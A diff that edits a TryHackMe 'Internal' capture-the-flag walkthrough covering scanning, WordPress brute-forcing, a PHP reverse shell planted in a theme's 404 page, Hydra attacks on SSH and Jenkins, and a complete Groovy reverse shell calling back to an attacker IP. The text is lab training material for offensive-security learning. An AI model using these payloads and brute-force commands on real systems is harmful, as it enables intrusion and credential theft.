@@ -13,18 +13,19 @@ These notes are from a challenge I did @[tryhackme](https://tryhackme.com) calle
 
 ## First Checks
 
-Let's add victim.thm to the hosts file as requested and run nmap, niktio and gobuster to scan the target.
+Add the room hostname `internal.thm`, keeping `victim.thm` as an alias used in these notes. Replace the historical IP with your current instance address. The redirection must run with elevated privileges, not just `echo`.
 
 ``` sh
-sudo echo 10.10.156.30 victim.thm >> /etc/hosts
-echo victim.thm
+IP=10.10.156.30
+printf '%s internal.thm victim.thm\n' "$IP" | sudo tee -a /etc/hosts
 nmap -sC -sV victim.thm
 nikto -h victim.thm
+gobuster dir -w /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt -u "http://$IP"
 ```
 
 nmap output
 
-``` sh
+``` txt
 nmap -sC -sV $IP
 Nmap scan report for 10.10.156.30
 Host is up (0.020s latency).
@@ -46,7 +47,7 @@ Nmap done: 1 IP address (1 host up) scanned in 8.50 seconds
 
 nikto output
 
-``` sh
+``` txt
 nikto -h $IP
 - Nikto v2.1.6
 ---------------------------------------------------------------------------
@@ -72,7 +73,7 @@ nikto -h $IP
 + 1 host(s) tested
 ```
 
-output "gobuster output"
+Historical Gobuster output:
 
 ``` txt
 gobuster dir -w /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt -u http://10.10.156.30:80
@@ -84,7 +85,13 @@ gobuster dir -w /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt -u 
 /server-status        (Status: 403) [Size: 277]
 ```
 
-Wordpress output
+WordPress scan command:
+
+``` sh
+wpscan --url "http://$IP/wordpress/" -P /usr/share/wordlists/rockyou.txt -U admin
+```
+
+Historical WPScan output:
 
 ``` txt
 wpscan --url http://10.10.156.30/wordpress -P rockyou.txt -U admin
@@ -164,15 +171,15 @@ The wordpress page reveals a private note on credentials of william being willia
 
 ## Wordpress php reverse shell
 
-I used this [php reverse shell](https://github.com/ivan-sincek/php-reverse-shell), modified IP and port and uploaded it to the wordpress 404 page. Now time to start netcat on the chosen port e.g.```nc -lvnp 6666``` and call a page that doesn't exist e.g.```/blog/index.php/2020/08/03/50/``` with e.g. curl.
+I used this [PHP reverse shell](https://github.com/ivan-sincek/php-reverse-shell), modified its callback IP and port, and edited the active WordPress theme's `404.php`. Start Netcat on the same port, for example `nc -lvnp 6666`, then request a nonexistent route in that installation. If editing the theme under `/wordpress/`, trigger a route under `/wordpress/`; the original `/blog/index.php/2020/08/03/50/` example only applies if `/blog/` uses that same edited theme.
 
-We now get a reverse shell but no TTY so we can try this: ```python -c 'import pty; pty.spawn("/bin/sh")'``` or this```/bin/sh -i```.
+The reverse shell has no TTY. If Python 3 is installed, `python3 -c 'import pty; pty.spawn("/bin/sh")'` allocates a PTY on the target. `/bin/sh -i` starts an interactive shell but does not allocate a PTY or fully restore local terminal handling.
 
 Let's have a look around:
 
 /etc/passwd output
 
-``` sh
+``` txt
 cat /etc/passwd
 root:x:0:0:root:/root:/bin/bash
 daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
@@ -216,9 +223,13 @@ hydra -l aubreanna -P rockyou.txt 10.10.156.30 ssh
 In parallel we can look for files containing "aubreanna":
 
 ``` sh
-find ./ -type f -iname "*.txt" -exec grep -l "aubreanna" {} \; 2>/dev/null
-./opt/wp-save.txt
-cat wp-save.txt
+find / -type f -iname "*.txt" -exec grep -il "aubreanna" {} \; 2>/dev/null
+cat /opt/wp-save.txt
+```
+
+The matching note:
+
+``` txt
 Bill,
 
 Aubreanna needed these credentials for something later.  Let her know you have them and where they are.
@@ -232,7 +243,7 @@ So let's login via aubreanna: ```ssh aubreanna@victim.thm``` and we find the fir
 
 Unfortunately```sudo -l``` is not allowed
 
-``` sh
+``` txt
 aubreanna@internal:~$ sudo -l
 [sudo] password for aubreanna:
 Sorry, user aubreanna may not run sudo on internal.
@@ -245,7 +256,7 @@ Let's try running linpeas on the system to find something interesting:
 From the Kali system
 
 ``` sh
-wget https://raw.githubusercontent.com/carlospolop/privilege-escalation-awesome-scripts-suite/master/linPEAS/linpeas.sh
+wget -O linpeas.sh https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh
 scp linpeas.sh aubreanna@victim.thm:~/linpeas.sh
 ```
 
@@ -256,7 +267,7 @@ chmod +x linpeas.sh
 ./linpeas.sh
 ```
 
-Interessting finds are the mysqladmin credentials:
+An interesting find is the WordPress database account, not a MySQL administrator account. These credentials alone do not imply MySQL root privileges:
 
 ```log
 ╔══════════╣ Analizing Wordpress Files (limit 70)
@@ -267,7 +278,7 @@ define( 'DB_PASSWORD', 'wordpress123' );
 define( 'DB_HOST', 'localhost' );
 ```
 
-We also see we have Sudo running in version```1.8.21``` and a check with searchsploit```searchsploit sudo``` reveals a vulnerability to```1.8.20``` "Sudo 1.8.20 - 'get_process_ttyname()' Local Privilege Escalation", but no luck running the [exploit](https://www.exploit-db.com/raw/42183).
+The recorded Sudo version is `1.8.21`, while `searchsploit sudo` returned the older "Sudo 1.8.20 - 'get_process_ttyname()' Local Privilege Escalation" entry. A search result is not proof that this installed version and configuration are vulnerable. The following [exploit attempt](https://www.exploit-db.com/raw/42183) failed and is not the working escalation path:
 
 @Kali
 
@@ -282,6 +293,11 @@ scp exploit aubreanna@10.10.156.30:~/exploit
 ``` sh
 chmod +x exploit
 ./exploit
+```
+
+Recorded failure:
+
+``` txt
 died in main: 57
 ```
 
@@ -294,14 +310,14 @@ In the home folder of aubreanna there is txt mentioning a local jenkins server.
 From kali lets tunnel local port 31340 with ssh to "127.0.0.1:8080" on victim.thm (which we modified at the beginning).
 
 ``` sh
-ssh -g -L31340:127.0.0.1:8080 -l aubreanna victim.thm
+ssh -N -o ExitOnForwardFailure=yes -L 127.0.0.1:31340:127.0.0.1:8080 aubreanna@victim.thm
 ```
 
-We can the open jenkins from your kali machine e.g. <http://localhost:31340> and analyse the login prompt with burpsuite:
+Keep the tunnel running and open Jenkins on Kali at <http://localhost:31340>. The destination `127.0.0.1:8080` is resolved on `victim.thm`, not Kali. The historical Burp screenshot below uses local port **31337**; the tunnel and Hydra examples here consistently use **31340**.
 
 ![_internal_burpsuite](_internal_burpsuite.webp)
 
-Using the information from the intercepted post command of a failed login attempt we can build the hdyra brute-force attack:
+Using the intercepted POST form and its failure message, we can build the Hydra command:
 
 ``` sh
 hydra -l admin -P /usr/share/wordlists/rockyou.txt localhost -s 31340 http-post-form "/j_acegi_security_check:j_username=admin&j_password=^PASS^&from=&Submit=Sign+in:F=Invalid"
@@ -309,19 +325,39 @@ hydra -l admin -P /usr/share/wordlists/rockyou.txt localhost -s 31340 http-post-
 
 ## Jenkins groovy reverse shell
 
-Luckily the password is simple and cracked rather fast using the rockyou.txt. Now that we are logged in as admin in the Jenkins portal let's run [this groovy reverse shell](https://gist.githubusercontent.com/frohoff/fed1ffaab9b9beeb1c76/raw/7cfa97c7dc65e2275abfb378101a505bfb754a95/revsh.groovy) in the jenkins script conosole and just changed "cmd" to "/bin/bash" as well as IP and port and started a new netcat session on port 7777
+The password was found in rockyou.txt. In the Jenkins Script Console, I used [this Groovy reverse shell](https://gist.githubusercontent.com/frohoff/fed1ffaab9b9beeb1c76/raw/7cfa97c7dc65e2275abfb378101a505bfb754a95/revsh.groovy) with `/bin/bash`, the current attacker VPN address and port 7777. Start the matching listener with `nc -lvnp 7777`. This formatted version uses Java 8's `isAlive()` rather than silently catching every exception:
 
 ```groovy
-String host="10.9.193.173";
-int port=7777;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
+String host = "10.9.193.173";
+int port = 7777;
+Process p = new ProcessBuilder("/bin/bash").redirectErrorStream(true).start();
+Socket s = new Socket(host, port);
+try {
+    InputStream pi = p.getInputStream(), si = s.getInputStream();
+    OutputStream po = p.getOutputStream(), so = s.getOutputStream();
+    while (!s.isClosed()) {
+        while (pi.available() > 0) so.write(pi.read());
+        while (si.available() > 0) po.write(si.read());
+        so.flush();
+        po.flush();
+        if (!p.isAlive()) break;
+        Thread.sleep(50);
+    }
+} finally {
+    p.destroy();
+    s.close();
+}
 ```
 
 We now have a reverse shell as user jenkins.
 
 ``` sh
 find / -type f -iname "*.txt" 2>/dev/null
+```
+
+Recorded results:
+
+``` txt
 /opt/note.txt
 /var/jenkins_home/userContent/readme.txt
 /var/jenkins_home/war/images/atom-license.txt
@@ -339,10 +375,9 @@ find / -type f -iname "*.txt" 2>/dev/null
 ...
 ```
 
-The list is a little longer but the only interesting text file seems to be the note.
+The list is longer, but `/opt/note.txt` is the useful note. Read it with `cat /opt/note.txt`:
 
 ``` txt
-cat note.txt
 Aubreanna,
 
 Will wanted these credentials secured behind the Jenkins container since we have several layers of defense here.  Use them if you
@@ -355,5 +390,10 @@ Let ssh as root and see if we find the flag :)
 
 ``` sh
 ssh root@victim.thm
-root@internal:~# cat root.txt
+```
+
+In the resulting remote root shell:
+
+``` sh
+cat /root/root.txt
 ```
